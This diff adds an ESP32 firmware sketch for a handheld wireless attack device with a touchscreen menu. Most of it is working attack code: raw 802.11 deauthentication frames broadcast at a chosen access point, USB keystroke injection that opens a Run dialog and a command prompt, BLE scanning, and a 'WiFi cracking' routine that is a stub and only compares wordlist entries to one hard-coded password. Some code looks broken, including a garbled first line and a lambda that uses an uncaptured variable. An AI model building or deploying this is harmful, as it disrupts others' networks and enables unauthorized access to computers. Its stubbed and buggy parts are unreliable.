@@ -1,0 +1,537 @@
+8#include <Arduino.h>
+#include <SPI.h>
+#include <SD.h>
+#include <WiFi.h>
+#include <esp_wifi.h>
+#include <esp_bt.h>
+#include <BLEDevice.h>
+#include <BLEUtils.h>
+#include <BLEAdvertising.h>
+#include "lvgl.h"
+#include "HID-Project.h"
+
+// Pins - modify as per your hardware
+#define TFT_CS   5
+#define TFT_DC   23
+#define TFT_MOSI 19
+#define TFT_SCLK 18
+#define TFT_RST  22
+#define SD_CS    13
+#define VIB_MOTOR_PIN 26
+#define RF_TX_PIN 32
+#define EMERGENCY_STOP_PIN 27
+
+// SPI Display & LVGL
+static lv_disp_draw_buf_t draw_buf;
+static lv_color_t buf1[LV_HOR_RES_MAX * 20];
+
+// Constants
+#define MAX_SSID_LEN 32
+#define MAX_DEVICES 50
+#define DEAUTH_PACKET_COUNT 50
+#define BEACON_INTERVAL 100
+#define MAX_WORD_LEN 64
+#define ATTACK_TIMEOUT 30000
+
+// Global Variables
+char target_ssid[MAX_SSID_LEN] = "TestNetwork";
+char target_bssid[18] = "11:22:33:44:55:66";  // 17 chars + null
+int target_channel = 6;  // Added channel tracking
+BLEAdvertisedDevice* bleDevices[MAX_DEVICES] = {nullptr};
+int bleDeviceCount = 0;
+File wordlistFile;
+bool attacking = false;
+unsigned long attackStartTime = 0;
+bool emergencyStop = false;
+
+// HID Payloads (zero-padded)
+const uint8_t HID_PAYLOADS[][8] = {
+  {KEY_LEFT_CTRL, KEY_LEFT_ALT, KEY_DELETE, 0, 0, 0, 0, 0},  // Ctrl+Alt+Del
+  {KEY_RETURN, 0, 0, 0, 0, 0, 0, 0},                        // Enter
+  {KEY_LEFT_GUI, 'r', 0, 0, 0, 0, 0, 0},                    // Win+R
+  {'c','m','d', KEY_RETURN, 0, 0, 0, 0}                      // cmd + Enter
+};
+const char* HID_NAMES[] = {
+  "Ctrl+Alt+Del", "Enter", "Run Dialog", "Open CMD"
+};
+
+// UI Elements
+lv_obj_t *list = nullptr;
+lv_obj_t *statusBar = nullptr;
+lv_obj_t *currentScreen = nullptr;
+lv_obj_t *emergencyBtn = nullptr;
+
+// Forward declarations
+void show_home_screen();
+
+// ---- Security Utilities ----
+bool isValidMAC(const char* mac) {
+  int i = 0, s = 0;
+  while (*mac) {
+    if (isxdigit(*mac)) i++;
+    else if (*mac == ':') s++;
+    else return false;
+    mac++;
+  }
+  return (i == 12 && s == 5);
+}
+
+void vibrate_alert(uint8_t duration) {
+  digitalWrite(VIB_MOTOR_PIN, HIGH);
+  delay(duration);
+  digitalWrite(VIB_MOTOR_PIN, LOW);
+}
+
+void update_status(const char* message) {
+  if (statusBar) lv_label_set_text(statusBar, message);
+  Serial.println(message);
+}
+
+void emergency_stop() {
+  digitalWrite(RF_TX_PIN, LOW);
+  WiFi.mode(WIFI_OFF);
+  btStop();
+  attacking = false;
+  emergencyStop = true;
+  
+  // Close wordlist file if open
+  if (wordlistFile) {
+    wordlistFile.close();
+  }
+  
+  for (int i = 0; i < 3; i++) {
+    vibrate_alert(200);
+    delay(200);
+  }
+  update_status("EMERGENCY STOP!");
+}
+
+bool sd_init() { 
+  bool res = SD.begin(SD_CS);
+  if (!res) Serial.println("SD Card init failed");
+  return res;
+}
+
+// ==== LVGL Display Driver (Placeholder) ====
+static void my_disp_flush(lv_disp_drv_t *disp, const lv_area_t *area, lv_color_t *color_p) {
+  // TODO: Implement actual TFT flush
+  lv_disp_flush_ready(disp);
+}
+
+void display_init() {
+  lv_init();
+  lv_disp_draw_buf_init(&draw_buf, buf1, NULL, LV_HOR_RES_MAX * 20);
+  
+  static lv_disp_drv_t disp_drv;
+  lv_disp_drv_init(&disp_drv);
+  disp_drv.flush_cb = my_disp_flush;
+  disp_drv.draw_buf = &draw_buf;
+  disp_drv.hor_res = 240; // example
+  disp_drv.ver_res = 320;
+  lv_disp_drv_register(&disp_drv);
+}
+
+// ---- UI Components ----
+void add_back_button(lv_obj_t *screen, void (*cb)()) {
+  lv_obj_t *btn = lv_btn_create(screen);
+  lv_obj_set_size(btn, 80, 40);
+  lv_obj_align(btn, LV_ALIGN_TOP_LEFT, 10, 10);
+  lv_obj_t *label = lv_label_create(btn);
+  lv_label_set_text(label, LV_SYMBOL_LEFT);
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) {
+    if (cb) cb();
+  }, LV_EVENT_CLICKED, NULL);
+}
+
+void create_emergency_button() {
+  emergencyBtn = lv_btn_create(lv_scr_act());
+  lv_obj_set_size(emergencyBtn, 60, 60);
+  lv_obj_align(emergencyBtn, LV_ALIGN_BOTTOM_RIGHT, -10, -10);
+  lv_obj_set_style_bg_color(emergencyBtn, lv_color_hex(0xFF0000), 0);
+  lv_obj_t *label = lv_label_create(emergencyBtn);
+  lv_label_set_text(label, "STOP");
+  lv_obj_add_event_cb(emergencyBtn, [](lv_event_t *e) {
+    emergency_stop();
+  }, LV_EVENT_CLICKED, NULL);
+}
+
+void create_watchdog_reset_button() {
+  lv_obj_t *btn = lv_btn_create(lv_scr_act());
+  lv_obj_set_size(btn, 80, 40);
+  lv_obj_align(btn, LV_ALIGN_BOTTOM_LEFT, 10, -10);
+  lv_obj_t *label = lv_label_create(btn);
+  lv_label_set_text(label, "WDT Reset");
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) {
+    ESP.restart();
+  }, LV_EVENT_CLICKED, NULL);
+}
+
+void create_list_screen(const char* title) {
+  if (currentScreen) {
+    lv_obj_del(currentScreen);
+  }
+  currentScreen = lv_obj_create(NULL);
+  lv_scr_load(currentScreen);
+  
+  lv_obj_t *header = lv_label_create(currentScreen);
+  lv_label_set_text(header, title);
+  lv_obj_align(header, LV_ALIGN_TOP_MID, 0, 10);
+  
+  list = lv_list_create(currentScreen);
+  lv_obj_set_size(list, LV_PCT(90), LV_PCT(70));
+  lv_obj_align(list, LV_ALIGN_BOTTOM_MID, 0, -10);
+  
+  add_back_button(currentScreen, show_home_screen);
+  create_emergency_button();
+  create_watchdog_reset_button();
+  
+  statusBar = lv_label_create(currentScreen);
+  lv_obj_align(statusBar, LV_ALIGN_BOTTOM_MID, 0, -5);
+  lv_label_set_text(statusBar, "Ready");
+}
+
+// ---- Wi-Fi Callback for SSID selection ----
+void wifi_ssid_selected_cb(lv_event_t *e) {
+  int idx = (intptr_t)lv_event_get_user_data(e);
+  strncpy(target_ssid, WiFi.SSID(idx).c_str(), MAX_SSID_LEN - 1);
+  target_ssid[MAX_SSID_LEN - 1] = '\0';
+  String bssidStr = WiFi.BSSIDstr(idx);
+  bssidStr.toCharArray(target_bssid, sizeof(target_bssid));
+  target_channel = WiFi.channel(idx);  // Store channel
+  update_status("Target set");
+}
+
+// ---- Wi-Fi Tools ----
+void wifi_init() {
+  if (emergencyStop) return;
+  WiFi.mode(WIFI_MODE_APSTA);
+  esp_wifi_set_promiscuous(true);
+  WiFi.disconnect();
+}
+
+void wifi_scan() {
+  if (emergencyStop) return;
+  
+  WiFi.scanDelete();
+  update_status("Scanning...");
+  
+  // Blocking scan
+  int networks = WiFi.scanNetworks(false, true);
+  
+  if (networks < 0) {
+    update_status("Scan failed");
+    return;
+  }
+  
+  lv_obj_clean(list);
+  
+  for (int i = 0; i < networks; i++) {
+    lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_WIFI, WiFi.SSID(i).c_str());
+    lv_obj_add_event_cb(btn, wifi_ssid_selected_cb, LV_EVENT_CLICKED, (void*)(intptr_t)i);
+  }
+  
+  update_status("Scan complete");
+}
+
+void wifi_deauth_attack() {
+  if (emergencyStop || !isValidMAC(target_bssid)) {
+    update_status("Invalid target MAC");
+    return;
+  }
+  
+  wifi_init();
+  esp_wifi_set_channel(target_channel, WIFI_SECOND_CHAN_NONE);
+  
+  // Correct deauthentication packet structure
+  uint8_t packet[26] = {
+    0xC0, 0x00,                         // Frame Control (deauthentication)
+    0x00, 0x00,                         // Duration
+    0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, // Destination MAC (broadcast)
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Source MAC (target AP)
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // BSSID (target AP)
+    0x00, 0x00,                         // Sequence control
+    0x07, 0x00                          // Reason code (0x0007)
+  };
+
+  // Parse MAC address into packet
+  sscanf(target_bssid, "%2hhx:%2hhx:%2hhx:%2hhx:%2hhx:%2hhx",
+        &packet[10], &packet[11], &packet[12], 
+        &packet[13], &packet[14], &packet[15]);
+
+  // Copy source MAC to BSSID field
+  memcpy(&packet[16], &packet[10], 6);
+
+  attacking = true;
+  attackStartTime = millis();
+  
+  for (int i = 0; i < DEAUTH_PACKET_COUNT; i++) {
+    if (emergencyStop || millis() - attackStartTime > ATTACK_TIMEOUT) break;
+    
+    esp_wifi_80211_tx(WIFI_IF_STA, packet, sizeof(packet), false);
+    delay(50);
+    
+    if (i % 10 == 0) {
+      vibrate_alert(20);
+      lv_task_handler();
+    }
+  }
+  
+  attacking = false;
+  if (!emergencyStop) update_status("Deauth complete");
+}
+
+// ---- Bluetooth Tools ----
+class MyAdvertisedDeviceCallbacks: public BLEAdvertisedDeviceCallbacks {
+  void onResult(BLEAdvertisedDevice advertisedDevice) override {
+    // Check for duplicates
+    std::string addr = advertisedDevice.getAddress().toString();
+    for (int i = 0; i < bleDeviceCount; i++) {
+      if (bleDevices[i] && bleDevices[i]->getAddress().toString() == addr) {
+        return; // Duplicate found, skip
+      }
+    }
+    
+    if (bleDeviceCount < MAX_DEVICES) {
+      bleDevices[bleDeviceCount] = new BLEAdvertisedDevice(advertisedDevice);
+      update_status((String("Found: ") + advertisedDevice.getName()).c_str());
+      bleDeviceCount++;
+    }
+  }
+};
+
+void bt_cleanup() {
+  for (int i = 0; i < bleDeviceCount; i++) {
+    delete bleDevices[i];
+    bleDevices[i] = nullptr;
+  }
+  bleDeviceCount = 0;
+}
+
+void bt_scan() {
+  if (emergencyStop) return;
+  
+  bt_cleanup();
+  BLEDevice::deinit();
+  BLEDevice::init("");
+  
+  BLEScan *pScan = BLEDevice::getScan();
+  pScan->setAdvertisedDeviceCallbacks(new MyAdvertisedDeviceCallbacks(), true);
+  pScan->setActiveScan(true);
+  
+  update_status("BLE Scanning...");
+  BLEScanResults results = pScan->start(5, false);
+  
+  pScan->clearResults();
+  
+  lv_obj_clean(list);
+  for (int i = 0; i < bleDeviceCount; i++) {
+    if (!bleDevices[i]) continue;
+    
+    lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_BLUETOOTH, 
+                                    bleDevices[i]->getName().c_str());
+    // You may add callback here with device index if needed
+  }
+  update_status("Scan complete");
+}
+
+// ---- HID Tools ----
+void hid_inject(uint8_t payload_idx) {
+  if (emergencyStop || payload_idx >= sizeof(HID_PAYLOADS) / sizeof(HID_PAYLOADS[0]))
+    return;
+  
+  // Press keys
+  for (uint8_t i = 0; i < sizeof(HID_PAYLOADS[payload_idx]); i++) {
+    uint8_t key = HID_PAYLOADS[payload_idx][i];
+    if (key == 0) break;
+    Keyboard.press(key);
+  }
+  
+  delay(150);
+  
+  // Release all keys
+  Keyboard.releaseAll();
+  
+  vibrate_alert(100);
+  update_status("Payload injected");
+}
+
+void hid_btn_cb(lv_event_t *e) {
+  intptr_t idx = (intptr_t)lv_event_get_user_data(e);
+  hid_inject((uint8_t)idx);
+}
+
+// ---- BruteForce Tools ----
+void bruteforce_wifi() {
+  if (emergencyStop) return;
+  
+  if (!SD.exists("/wordlists/rockyou.txt")) {
+    update_status("Wordlist not found");
+    return;
+  }
+  
+  wordlistFile = SD.open("/wordlists/rockyou.txt", FILE_READ);
+  if (!wordlistFile) {
+    update_status("Read error opening wordlist");
+    return;
+  }
+  
+  char password[MAX_WORD_LEN];
+  attacking = true;
+  attackStartTime = millis();
+  static int counter = 0;
+  
+  while (wordlistFile.available() && !emergencyStop && 
+         millis() - attackStartTime < ATTACK_TIMEOUT) {
+         
+    int len = wordlistFile.readBytesUntil('\n', password, MAX_WORD_LEN - 1);
+    if (len <= 0) continue;
+    
+    password[len] = '\0';
+    
+    // Skip comments and empty lines
+    if (password[0] == '#' || password[0] == '\0') continue;
+    
+    // Simple password check (replace with actual WPA handshake verification)
+    if (strcmp(password, "password123") == 0) {
+      update_status("Password found: password123");
+      vibrate_alert(500);
+      break;
+    }
+    
+    counter++;
+    if (counter % 50 == 0) {
+      lv_label_set_text_fmt(statusBar, "Trying: %s...", password);
+      lv_task_handler();
+      delay(5); // Maintain UI responsiveness
+    }
+  }
+  
+  wordlistFile.close();
+  attacking = false;
+  
+  if (!emergencyStop && !wordlistFile.available()) {
+    update_status("No password found");
+  }
+}
+
+// ---- UI Screens ----
+void show_wifi_tools() {
+  create_list_screen("Wi-Fi Tools");
+  
+  lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_WIFI, "Scan Networks");
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) { wifi_scan(); }, LV_EVENT_CLICKED, NULL);
+  
+  btn = lv_list_add_btn(list, LV_SYMBOL_CLOSE, "Deauth Attack");
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) { wifi_deauth_attack(); }, LV_EVENT_CLICKED, NULL);
+}
+
+void show_bt_tools() {
+  create_list_screen("Bluetooth Tools");
+  
+  lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_BLUETOOTH, "Scan BLE Devices");
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) { bt_scan(); }, LV_EVENT_CLICKED, NULL);
+}
+
+void show_hid_tools() {
+  create_list_screen("HID Tools");
+  
+  for (int i = 0; i < sizeof(HID_PAYLOADS)/sizeof(HID_PAYLOADS[0]); i++) {
+    lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_KEYBOARD, HID_NAMES[i]);
+    lv_obj_add_event_cb(btn, hid_btn_cb, LV_EVENT_CLICKED, (void*)(intptr_t)i);
+  }
+}
+
+void show_bruteforce_tools() {
+  create_list_screen("BruteForce Tools");
+  
+  lv_obj_t *btn = lv_list_add_btn(list, LV_SYMBOL_WIFI, "Crack WiFi Handshake");
+  lv_obj_add_event_cb(btn, [](lv_event_t *e) { bruteforce_wifi(); }, LV_EVENT_CLICKED, NULL);
+}
+
+void show_home_screen() {
+  emergencyStop = false; // Reset emergency stop
+  
+  if (currentScreen) {
+    lv_obj_del(currentScreen);
+  }
+  currentScreen = lv_obj_create(NULL);
+  lv_scr_load(currentScreen);
+  
+  const char* buttons[] = {
+    "Wi-Fi Tools", "Bluetooth Tools", "HID Tools", "BruteForce Tools"
+  };
+  void (*actions[])() = {
+    show_wifi_tools, show_bt_tools, show_hid_tools, show_bruteforce_tools
+  };
+  
+  for (int i = 0; i < 4; i++) {
+    lv_obj_t *btn = lv_btn_create(currentScreen);
+    lv_obj_set_size(btn, 200, 50);
+    lv_obj_align(btn, LV_ALIGN_TOP_LEFT, 20, 20 + (i * 60));
+    lv_obj_t *label = lv_label_create(btn);
+    lv_label_set_text(label, buttons[i]);
+    lv_obj_add_event_cb(btn, [](lv_event_t *e) {
+      void (*action)() = (void (*)())lv_event_get_user_data(e);
+      action();
+    }, LV_EVENT_CLICKED, (void*)actions[i]);
+  }
+  
+  statusBar = lv_label_create(currentScreen);
+  lv_obj_align(statusBar, LV_ALIGN_BOTTOM_MID, 0, -10);
+  lv_label_set_text(statusBar, "System Ready");
+  
+  create_emergency_button();
+  create_watchdog_reset_button();
+}
+
+// ---- Core Functions ----
+void setup() {
+  Serial.begin(115200);
+  
+  pinMode(VIB_MOTOR_PIN, OUTPUT); 
+  digitalWrite(VIB_MOTOR_PIN, LOW);
+  pinMode(RF_TX_PIN, OUTPUT); 
+  digitalWrite(RF_TX_PIN, LOW);
+  pinMode(EMERGENCY_STOP_PIN, INPUT_PULLUP);
+  
+  display_init();
+  
+  if (!sd_init()) {
+    update_status("SD init failed!");
+  } else {
+    if (!SD.exists("/wordlists")) {
+      SD.mkdir("/wordlists");
+    }
+  }
+  
+  wifi_init();
+  BLEDevice::init("");
+  Keyboard.begin();
+  
+  show_home_screen();
+  vibrate_alert(40);
+}
+
+void loop() {
+  static unsigned long lastEmergencyCheck = 0;
+  
+  if (digitalRead(EMERGENCY_STOP_PIN) == LOW && millis() - lastEmergencyCheck > 500) {
+    lastEmergencyCheck = millis();
+    emergency_stop();
+  }
+  
+  if (attacking && millis() - attackStartTime > ATTACK_TIMEOUT) {
+    attacking = false;
+    digitalWrite(RF_TX_PIN, LOW);
+    
+    // Close wordlist if open
+    if (wordlistFile) {
+      wordlistFile.close();
+    }
+    
+    update_status("Attack timeout");
+  }
+  
+  lv_task_handler();
+  delay(5);
+}
